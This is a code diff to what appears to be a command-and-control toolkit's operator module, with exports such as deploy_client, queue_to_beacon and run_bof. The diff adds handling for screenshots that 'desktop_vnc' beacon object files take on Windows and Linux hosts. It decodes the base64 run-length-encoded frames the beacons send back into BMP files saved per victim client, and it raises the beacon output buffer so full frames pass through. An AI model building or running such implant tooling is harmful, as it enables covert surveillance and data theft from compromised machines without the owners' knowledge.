@@ -44,6 +44,7 @@ import urllib.error
 import urllib.parse
 import urllib.request
 from dataclasses import dataclass, field
+from datetime import UTC, datetime
 from pathlib import Path
 from typing import Any
 
@@ -327,7 +328,9 @@ def beacon_runtime_config(
             ],
             "verify_tls": False,
         },
-        "bof": {"download_chunk_size": 4096, "output_buffer_size": 65536},
+        # Desktop captures (bof desktop_vnc snap) stream base64 through
+        # the captured output; 256 KiB keeps a half-scale RLE frame intact.
+        "bof": {"download_chunk_size": 4096, "output_buffer_size": 262144},
         "backoff": {"base_seconds": 6, "max_seconds": 300},
     }
 
@@ -1763,6 +1766,184 @@ def bof_results(
     return list(reversed(bof_rows))[: max(1, limit)]
 
 
+_DESKTOP_HEADER_RE = re.compile(
+    r"LZDESKTOP1\s+size=(\d+)x(\d+)\s+scale=(\d+)\s+fmt=gray-rle\s+b64=(\d+)",
+)
+_DESKTOP_B64_RE = re.compile(r"^[A-Za-z0-9+/=\r\n]+$")
+_SCREENSHOT_DIRNAME = "screenshots"
+_BMP_HEADER_LEN = 54
+_BMP_PALETTE_LEN = 1024
+_DESKTOP_BOFS: dict[str, str] = {"windows": "desktop_vnc", "linux": "desktop_vnc_linux"}
+
+
+def desktop_bof_for_client(platform: str) -> str:
+    """Return the desktop BOF catalog name for a beacon platform.
+
+    Args:
+        platform: ``client`` field of a beacon history record
+            (``windows`` or a linux client id).
+
+    Returns:
+        ``desktop_vnc`` for windows beacons, ``desktop_vnc_linux`` for
+        the BlackSandBeacon linux clients.
+    """
+    return _DESKTOP_BOFS["windows" if platform == "windows" else "linux"]
+
+
+def extract_desktop_capture(output: str) -> dict[str, Any] | None:
+    """Parse one ``LZDESKTOP1`` capture block out of a BOF output.
+
+    The desktop BOFs stream ``<header> b64=<n>\\n<base64>\\n``; the base64
+    decodes to RLE pairs ``(run, gray)`` for an 8-bit grayscale frame.
+
+    Args:
+        output: Full beacon history ``output`` field for one bof run.
+
+    Returns:
+        ``{width, height, scale, b64, raw}`` or None when no capture
+        block is present or the base64 payload is truncated.
+    """
+    if not output:
+        return None
+    match = _DESKTOP_HEADER_RE.search(output)
+    if not match:
+        return None
+    width, height, scale, b64_len = (int(part) for part in match.groups())
+    expected = int(b64_len)
+    start = match.end()
+    # Skip the newline after the header, then collect the base64 body.
+    tail = output[start:]
+    lines = []
+    collected = 0
+    for line in tail.splitlines():
+        if not line or not _DESKTOP_B64_RE.match(line):
+            if collected >= expected:
+                break
+            if lines:
+                break
+            continue
+        lines.append(line)
+        collected += len(line)
+        if collected >= expected:
+            break
+    b64_text = "".join(lines)[:expected]
+    if collected < expected:
+        return None
+    try:
+        raw = base64.b64decode(b64_text, validate=False)
+    except (ValueError, TypeError):
+        return None
+    return {"width": width, "height": height, "scale": scale, "b64": b64_text, "raw": raw}
+
+
+def expand_rle_gray(raw: bytes, width: int, height: int) -> bytes:
+    """Expand the BOF ``(run, gray)`` RLE pairs into row-major gray bytes.
+
+    Args:
+        raw: Decoded RLE payload from :func:`extract_desktop_capture`.
+        width: Frame width in pixels.
+        height: Frame height in pixels.
+
+    Returns:
+        ``width * height`` bytes of 8-bit grayscale (padded when the
+        payload ends early).
+
+    Raises:
+        ValueError: Payload shorter than the frame.
+    """
+    total = width * height
+    out = bytearray(total)
+    index = 0
+    for offset in range(0, len(raw) - 1, 2):
+        run = raw[offset]
+        value = raw[offset + 1]
+        if index + run > total:
+            run = total - index
+        out[index : index + run] = bytes([value]) * run
+        index += run
+        if index >= total:
+            break
+    if index < total:
+        raise ValueError(f"RLE payload short: {index}/{total} pixels")
+    return bytes(out)
+
+
+def gray_to_bmp(gray: bytes, width: int, height: int) -> bytes:
+    """Render 8-bit grayscale pixels as a viewable BMP file.
+
+    Args:
+        gray: ``width * height`` grayscale bytes, top-down order.
+        width: Frame width.
+        height: Frame height.
+
+    Returns:
+        BMP file bytes (54-byte header + 256-entry gray palette +
+        bottom-up padded rows).
+    """
+    row_size = (width + 3) & ~3
+    pixel_bytes = row_size * height
+    file_size = _BMP_HEADER_LEN + _BMP_PALETTE_LEN + pixel_bytes
+    header = bytearray()
+    header += b"BM"
+    header += file_size.to_bytes(4, "little")
+    header += b"\x00\x00\x00\x00"
+    header += (_BMP_HEADER_LEN + _BMP_PALETTE_LEN).to_bytes(4, "little")
+    header += (40).to_bytes(4, "little")
+    header += int(width).to_bytes(4, "little")
+    header += int(height).to_bytes(4, "little")
+    header += (1).to_bytes(2, "little")
+    header += (8).to_bytes(2, "little")
+    header += (0).to_bytes(4, "little")
+    header += pixel_bytes.to_bytes(4, "little")
+    header += (2835).to_bytes(4, "little")
+    header += (2835).to_bytes(4, "little")
+    header += (256).to_bytes(4, "little")
+    header += (256).to_bytes(4, "little")
+    palette = bytearray()
+    for value in range(256):
+        palette += bytes([value, value, value, 0])
+    rows = bytearray()
+    for y in range(height - 1, -1, -1):
+        row = gray[y * width : (y + 1) * width]
+        rows += row
+        rows += b"\x00" * (row_size - width)
+    return bytes(header) + bytes(palette) + bytes(rows)
+
+
+def save_desktop_capture(
+    client_id: str,
+    output: str,
+    config: BofDeliveryConfig | None = None,
+) -> str | None:
+    """Decode the latest capture block of one BOF output into a BMP.
+
+    Args:
+        client_id: Beacon client id, used in the artefact filename.
+        output: Beacon history ``output`` field.
+        config: Optional delivery configuration override.
+
+    Returns:
+        The saved artefact path, or None when the output holds no
+        complete capture block.
+    """
+    capture = extract_desktop_capture(output)
+    if not capture:
+        return None
+    try:
+        gray = expand_rle_gray(capture["raw"], capture["width"], capture["height"])
+    except ValueError as exc:
+        log.warning("desktop capture truncated for %s: %s", client_id, exc)
+        return None
+    bmp = gray_to_bmp(gray, capture["width"], capture["height"])
+    cfg = config or BofDeliveryConfig()
+    out_dir = Path(cfg.sessions_dir) / _SCREENSHOT_DIRNAME
+    out_dir.mkdir(parents=True, exist_ok=True)
+    stamp = datetime.now(UTC).strftime("%Y%m%dT%H%M%SZ")
+    path = out_dir / f"{sanitize_client_id(client_id)}_{stamp}_{capture['width']}x{capture['height']}.bmp"
+    path.write_bytes(bmp)
+    return str(path)
+
+
 __all__ = [
     "BofDeliveryConfig",
     "ClientAddon",
@@ -1771,11 +1952,16 @@ __all__ = [
     "c2_reachable",
     "delivery_command",
     "deploy_client",
+    "desktop_bof_for_client",
+    "extract_desktop_capture",
+    "expand_rle_gray",
+    "gray_to_bmp",
     "load_client_addon",
     "queue_to_beacon",
     "recent_beacons",
     "run_bof",
     "run_bof_train",
+    "save_desktop_capture",
     "stage_bof",
     "stage_client",
     "staging_dir",
